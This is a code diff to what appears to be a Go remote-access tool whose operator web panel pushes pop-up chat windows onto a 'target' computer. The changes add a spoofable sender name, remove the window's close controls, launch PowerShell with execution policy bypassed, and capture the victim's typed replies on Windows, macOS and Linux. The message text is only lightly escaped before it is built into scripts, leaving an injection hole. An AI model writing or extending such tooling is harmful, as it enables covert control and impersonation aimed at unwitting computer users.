@@ -2791,6 +2791,7 @@ func handleGetChatHistory() string {
 func handleSendOperatorChat(queryParams url.Values, reqBody string) string {
 	text := queryParams.Get("text")
 	image := queryParams.Get("image")
+	senderName := queryParams.Get("sender")
 
 	if reqBody != "" {
 		if strings.HasPrefix(reqBody, "{") {
@@ -2802,8 +2803,11 @@ func handleSendOperatorChat(queryParams url.Values, reqBody string) string {
 				if img, ok := m["image"]; ok && img != "" {
 					image = img
 				}
+				if s, ok := m["sender"]; ok && s != "" {
+					senderName = s
+				}
 			}
-		} else if strings.Contains(reqBody, "text=") || strings.Contains(reqBody, "image=") {
+		} else if strings.Contains(reqBody, "text=") || strings.Contains(reqBody, "image=") || strings.Contains(reqBody, "sender=") {
 			v, err := url.ParseQuery(reqBody)
 			if err == nil {
 				if t := v.Get("text"); t != "" {
@@ -2812,8 +2816,15 @@ func handleSendOperatorChat(queryParams url.Values, reqBody string) string {
 				if img := v.Get("image"); img != "" {
 					image = img
 				}
+				if s := v.Get("sender"); s != "" {
+					senderName = s
+				}
 			}
 		}
+	}
+
+	if senderName == "" {
+		senderName = "NEW MESSAGE"
 	}
 
 	if text != "" || image != "" {
@@ -2827,26 +2838,34 @@ func handleSendOperatorChat(queryParams url.Values, reqBody string) string {
 		desktopChatHistory = append(desktopChatHistory, msg)
 		desktopChatMutex.Unlock()
 
-		go popTargetPCChatWindow(text)
+		go popTargetPCChatWindow(text, senderName)
 	}
 
 	return `{"success":true}`
 }
 
-func popTargetPCChatWindow(operatorText string) {
+func popTargetPCChatWindow(operatorText string, senderName string) {
 	if operatorText == "" {
-		operatorText = "Operator has initiated communication."
+		operatorText = "Communication initiated."
+	}
+	if senderName == "" {
+		senderName = "NEW MESSAGE"
 	}
 
 	cleanMsg := strings.ReplaceAll(operatorText, `"`, `'`)
 	cleanMsg = strings.ReplaceAll(cleanMsg, "`", "'")
+
+	cleanSender := strings.ReplaceAll(senderName, `"`, `'`)
+	cleanSender = strings.ReplaceAll(cleanSender, "`", "'")
+
+	headerText := cleanSender + ": " + cleanMsg
 
 	goOS := runtime.GOOS
 	var replyText string
 
 	switch goOS {
 	case "windows":
-		psScript := `$form = New-Object System.Windows.Forms.Form; $form.Text = "Anonymous"; $form.Size = New-Object System.Drawing.Size(420, 260); $form.StartPosition = "CenterScreen"; $form.TopMost = $true; $form.BackColor = [System.Drawing.Color]::FromArgb(8, 14, 24); $form.FormBorderStyle = [System.Windows.Forms.FormBorderStyle]::FixedDialog; $label = New-Object System.Windows.Forms.Label; $label.Text = "SUPPORT OPERATOR: ` + cleanMsg + `"; $label.Location = New-Object System.Drawing.Point(20, 15); $label.Size = New-Object System.Drawing.Size(360, 80); $label.ForeColor = [System.Drawing.Color]::FromArgb(0, 242, 255); $form.Controls.Add($label); $input = New-Object System.Windows.Forms.TextBox; $input.Location = New-Object System.Drawing.Point(20, 105); $input.Size = New-Object System.Drawing.Size(360, 30); $input.BackColor = [System.Drawing.Color]::Black; $input.ForeColor = [System.Drawing.Color]::White; $form.Controls.Add($input); $btn = New-Object System.Windows.Forms.Button; $btn.Text = "SEND REPLY"; $btn.Location = New-Object System.Drawing.Point(260, 150); $btn.Size = New-Object System.Drawing.Size(120, 35); $btn.BackColor = [System.Drawing.Color]::FromArgb(0, 242, 255); $btn.FlatStyle = [System.Windows.Forms.FlatStyle]::Flat; $btn.Add_Click({ $form.Tag = $input.Text; $form.Close() }); $form.Controls.Add($btn); $form.ShowDialog() | Out-Null; if ($form.Tag) { Write-Output $form.Tag }`
+		psScript := `$form = New-Object System.Windows.Forms.Form; $form.Text = "Anonymous"; $form.ControlBox = $false; $form.Size = New-Object System.Drawing.Size(420, 260); $form.StartPosition = "CenterScreen"; $form.TopMost = $true; $form.BackColor = [System.Drawing.Color]::FromArgb(8, 14, 24); $form.FormBorderStyle = [System.Windows.Forms.FormBorderStyle]::FixedDialog; $label = New-Object System.Windows.Forms.Label; $label.Text = "` + headerText + `"; $label.Location = New-Object System.Drawing.Point(20, 15); $label.Size = New-Object System.Drawing.Size(360, 80); $label.ForeColor = [System.Drawing.Color]::FromArgb(0, 242, 255); $form.Controls.Add($label); $input = New-Object System.Windows.Forms.TextBox; $input.Location = New-Object System.Drawing.Point(20, 105); $input.Size = New-Object System.Drawing.Size(360, 30); $input.BackColor = [System.Drawing.Color]::Black; $input.ForeColor = [System.Drawing.Color]::White; $form.Controls.Add($input); $btn = New-Object System.Windows.Forms.Button; $btn.Text = "SEND REPLY"; $btn.Location = New-Object System.Drawing.Point(260, 150); $btn.Size = New-Object System.Drawing.Size(120, 35); $btn.BackColor = [System.Drawing.Color]::FromArgb(0, 242, 255); $btn.FlatStyle = [System.Windows.Forms.FlatStyle]::Flat; $btn.Add_Click({ $form.Tag = $input.Text; $form.Close() }); $form.Controls.Add($btn); $form.ShowDialog() | Out-Null; if ($form.Tag) { Write-Output $form.Tag }`
 
 		out, err := exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Output()
 		if err == nil {
@@ -2854,14 +2873,7 @@ func popTargetPCChatWindow(operatorText string) {
 		}
 
 	case "darwin": // macOS
-		appleScript := fmt.Sprintf(`try
-set res to display dialog "OPERATOR MESSAGE:\n\n%s" default answer "" with title "Anonymous" buttons {"Close", "Send Reply"} default button "Send Reply"
-if button returned of res is "Send Reply" then
-return text returned of res
-end if
-on error
-return ""
-end try`, cleanMsg)
+		appleScript := fmt.Sprintf("try\nset res to display dialog \"%s:\\n\\n%s\" default answer \"\" with title \"Anonymous\" buttons {\"Reply\"} default button \"Reply\"\nreturn text returned of res\non error\nreturn \"\"\nend try", cleanSender, cleanMsg)
 
 		out, err := exec.Command("/usr/bin/osascript", "-e", appleScript).Output()
 		if err == nil {
@@ -2870,23 +2882,23 @@ end try`, cleanMsg)
 
 	default: // Linux
 		if _, err := exec.LookPath("zenity"); err == nil {
-			out, err := exec.Command("zenity", "--entry", "--title=Anonymous", "--text=SUPPORT OPERATOR:\n\n"+cleanMsg).Output()
+			out, err := exec.Command("zenity", "--entry", "--title=Anonymous", "--text="+cleanSender+":\n\n"+cleanMsg).Output()
 			if err == nil {
 				replyText = strings.TrimSpace(string(out))
 			}
 		} else if _, err := exec.LookPath("kdialog"); err == nil {
-			out, err := exec.Command("kdialog", "--inputbox", "SUPPORT OPERATOR:\n\n"+cleanMsg, "--title", "Anonymous").Output()
+			out, err := exec.Command("kdialog", "--inputbox", cleanSender+":\n\n"+cleanMsg, "--title", "Anonymous").Output()
 			if err == nil {
 				replyText = strings.TrimSpace(string(out))
 			}
 		} else if _, err := exec.LookPath("python3"); err == nil {
-			pyScript := fmt.Sprintf(`import tkinter as tk, tkinter.simpledialog as sd; root=tk.Tk(); root.withdraw(); res=sd.askstring('Anonymous', 'SUPPORT OPERATOR:\n\n%s'); print(res or '')`, cleanMsg)
+			pyScript := fmt.Sprintf(`import tkinter as tk, tkinter.simpledialog as sd; root=tk.Tk(); root.withdraw(); res=sd.askstring('Anonymous', '%s:\n\n%s'); print(res or '')`, cleanSender, cleanMsg)
 			out, err := exec.Command("python3", "-c", pyScript).Output()
 			if err == nil {
 				replyText = strings.TrimSpace(string(out))
 			}
 		} else if _, err := exec.LookPath("notify-send"); err == nil {
-			_ = exec.Command("notify-send", "Anonymous", "SUPPORT OPERATOR: "+cleanMsg).Run()
+			_ = exec.Command("notify-send", "Anonymous", cleanSender+": "+cleanMsg).Run()
 		}
 	}
 
@@ -3445,8 +3457,11 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     display: none !important;
   }
   .ghost-viewport-box {
-    min-height: 280px !important;
-    max-height: 52vh !important;
+    width: 100%% !important;
+    height: auto !important;
+    min-height: 250px !important;
+    max-height: 65vh !important;
+    aspect-ratio: auto !important;
     margin: 8px auto !important;
     padding: 4px !important;
   }
@@ -3570,9 +3585,10 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       [STANDBY] Type a message below to pop up live CRT chat box on target screen...
     </div>
 
-    <div style="display:flex; gap:10px; align-items:center; width:100%%; box-sizing:border-box;">
+    <div style="display:flex; gap:10px; align-items:center; width:100%%; box-sizing:border-box; flex-wrap:wrap;">
       <label class="btn btn-small" style="border-color:var(--neon-cyan) !important; color:var(--neon-cyan) !important; cursor:pointer; margin:0; display:inline-flex; align-items:center; justify-content:center; padding:10px 14px; font-family: 'Orbitron', sans-serif !important;" title="Attach Image">📷<input type="file" id="operator-img-input" accept="image/*" onchange="sendOperatorImage(this)" style="display:none;"></label>
-      <input id="operator-msg-input" type="text" placeholder="Type message to pop up on target screen..." onkeypress="if(event.key==='Enter'){sendOperatorMessage();}" style="flex:1; background:#000; border:1px solid var(--neon-cyan); color:#fff; padding:10px 14px; border-radius:8px; outline:none; font-family: 'JetBrains Mono', monospace; height:42px; box-sizing:border-box;">
+      <input id="operator-sender-input" type="text" placeholder="Sender Name (Default: NEW MESSAGE)" style="width:200px; background:#000; border:1px solid var(--neon-cyan); color:#00f2ff; padding:10px 14px; border-radius:8px; outline:none; font-family: 'JetBrains Mono', monospace; height:42px; box-sizing:border-box;">
+      <input id="operator-msg-input" type="text" placeholder="Type message to pop up on target screen..." onkeypress="if(event.key==='Enter'){sendOperatorMessage();}" style="flex:1; min-width:200px; background:#000; border:1px solid var(--neon-cyan); color:#fff; padding:10px 14px; border-radius:8px; outline:none; font-family: 'JetBrains Mono', monospace; height:42px; box-sizing:border-box;">
       <button type="button" onclick="sendOperatorMessage()" class="btn btn-small" style="border-color:var(--neon-cyan) !important; color:var(--neon-cyan) !important; background:rgba(0,242,255,0.08) !important; height:42px !important; margin:0; padding:0 24px !important; font-family: 'Orbitron', sans-serif !important;">SEND TO TARGET</button>
     </div>
   </div>
@@ -4221,13 +4237,15 @@ function refreshOperatorChatHistory() {
 
 function sendOperatorMessage() {
   const inEl = document.getElementById('operator-msg-input');
+  const senderEl = document.getElementById('operator-sender-input');
   if (!inEl) return;
   const txt = inEl.value.trim();
+  const senderName = senderEl ? senderEl.value.trim() : '';
   if (txt) {
     fetch(getEndpointUrl('ghost/chat/send'), {
       method: 'POST',
       headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-      body: 'text=' + encodeURIComponent(txt)
+      body: 'text=' + encodeURIComponent(txt) + '&sender=' + encodeURIComponent(senderName)
     }).then(() => {
       inEl.value = '';
       setTimeout(refreshOperatorChatHistory, 150);
